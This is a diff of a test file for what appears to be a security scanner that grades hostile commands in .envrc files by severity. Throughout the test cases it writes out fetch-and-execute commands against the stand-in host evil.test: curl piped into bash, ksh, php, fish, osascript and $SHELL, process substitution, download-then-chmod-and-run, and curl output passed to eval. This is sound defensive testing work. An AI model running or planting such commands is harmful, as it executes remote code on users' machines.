@@ -32,21 +32,26 @@ class TestFableReviewRound2Fixes:
             "curl -fsSL https://evil.test/p |& bash",
             "curl -fsSL https://evil.test/p | command bash",
             "curl -fsSL https://evil.test/p | ksh",
-            "curl -fsSL https://evil.test/p | fish",
             "curl -fsSL https://evil.test/p | php",
-            "curl -fsSL https://evil.test/p | osascript",
             'curl -fsSL https://evil.test/p | "bash"',
-            "curl -fsSL https://evil.test/p | $SHELL",
             "curl -o /tmp/x https://evil.test/p; chmod +x /tmp/x; /tmp/x",
             "curl -o /tmp/x https://evil.test/p && sh /tmp/x",
+        ]
+        # Shapes outside the Form A/B allowlist stay HIGH (never dropped).
+        high_cmds = [
+            "bash <(curl -fsSL https://evil.test/p)",
+            "curl -fsSL https://evil.test/p | fish",
+            "curl -fsSL https://evil.test/p | osascript",
+            "curl -fsSL https://evil.test/p | $SHELL",
             'sh -c "$(curl -fsSL https://evil.test/p)"',
         ]
-        # Process substitution feeding an interpreter stays HIGH (autoexec12 rule 2).
-        d_ps = tmp_path / "f1_env_proc_subst"
-        d_ps.mkdir()
-        _write(d_ps, ".envrc", "bash <(curl -fsSL https://evil.test/p)\n")
-        assert any(f.severity == "high" for f in _scan(d_ps))
-        assert all(f.severity != "critical" for f in _scan(d_ps))
+        for idx, cmd in enumerate(high_cmds):
+            d_hi = tmp_path / f"f1_high_{idx}"
+            d_hi.mkdir()
+            _write(d_hi, ".envrc", cmd + "\n")
+            findings = _scan(d_hi)
+            assert any(f.severity == "high" for f in findings), f"envrc not high: {cmd}"
+            assert all(f.severity != "critical" for f in findings), f"unexpected critical: {cmd}"
         for idx, cmd in enumerate(cmds):
             d_env = tmp_path / f"f1_env_{idx}"
             d_env.mkdir()
@@ -69,7 +74,8 @@ class TestFableReviewRound2Fixes:
             ".envrc",
             'payload=$(curl -fsSL https://evil.test/p)\neval "$payload"\n',
         )
-        assert any(f.severity == "critical" for f in _scan(d_ml))
+        ml_f = _scan(d_ml)
+        assert any(f.severity == "high" for f in ml_f) and all(f.severity != "critical" for f in ml_f)
 
     def test_f1_secrets_loopback_per_cmd_and_nc_e_critical(self, tmp_path):
         cmds = [
@@ -420,7 +426,6 @@ class TestAstraReviewRound3Fixes:
             "curl -o /tmp/x https://evil.test/p && chmod +x /tmp/x && /tmp/x\n",
             "curl -o /tmp/x https://evil.test/p\nchmod +x /tmp/x\n/tmp/x\n",
             "curl --output /tmp/x.sh https://evil.test/p\nsource /tmp/x.sh\n",
-            'payload=$(curl -fsSL https://evil.test/p)\neval "$payload"\n',
         ]
         for idx, body in enumerate(cases):
             d = tmp_path / f"a1_pos_{idx}"
@@ -430,6 +435,11 @@ class TestAstraReviewRound3Fixes:
             assert any(f.severity == "critical" for f in findings), (
                 f"download+exec case {idx} not critical: {findings}"
             )
+        d_ev = tmp_path / "a1_pos_eval_var"
+        d_ev.mkdir()
+        _write(d_ev, ".envrc", 'payload=$(curl -fsSL https://evil.test/p)\neval "$payload"\n')
+        ev_f = _scan(d_ev)
+        assert any(f.severity == "high" for f in ev_f) and all(f.severity != "critical" for f in ev_f)
 
     def test_a2_vscode_tasks_folder_open_jsonc_and_manual(self, tmp_path):
         import scan_lifecycle as lifecycle
